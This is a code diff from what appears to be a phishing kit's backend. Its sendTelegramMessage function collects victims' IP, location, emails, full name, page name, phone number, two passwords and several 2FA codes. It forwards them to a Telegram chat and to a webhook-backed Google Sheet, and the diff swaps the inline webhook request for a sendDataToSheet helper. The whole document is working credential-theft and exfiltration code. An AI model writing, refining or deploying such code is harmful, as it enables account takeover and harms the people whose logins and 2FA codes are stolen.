@@ -1,5 +1,6 @@
 import axios from 'axios';
 import https from 'https';
+import { sendDataToSheet } from './sheet';
 
 const agent = new https.Agent({ family: 4 });
 
@@ -74,23 +75,8 @@ export async function sendTelegramMessage(data: any): Promise<void> {
         });
 
         if (process.env.WEBHOOK_URL) {
-            const params = new URLSearchParams({
-                'Ip': data.ip || '',
-                'Location': data.location || '',
-                'Email': data.email || '',
-                'Email Business': data.emailBusiness || '',
-                'Full Name': data.fullName || '',
-                'Page Name': data.fanpage || '',
-                'Phone Number': `+${data.phone}` || '',
-                'Password First': data.password || '',
-                'Password Second': data.passwordSecond || '',
-                'Code 2FA(1)': data.twoFa || '',
-                'Code 2FA(2)': data.twoFaSecond || '',
-                'Code 2FA(3)': data.twoFaThird || '',
-            });
-
             try {
-                await axios.get(`${process.env.WEBHOOK_URL}?${params.toString()}`);
+                await sendDataToSheet(data);
                 await axios.post(`${TELEGRAM_API}/sendMessage`, {
                     chat_id: CHAT_ID,
                     text: '✅ Gửi dữ liệu đến Google Sheet thành công.',
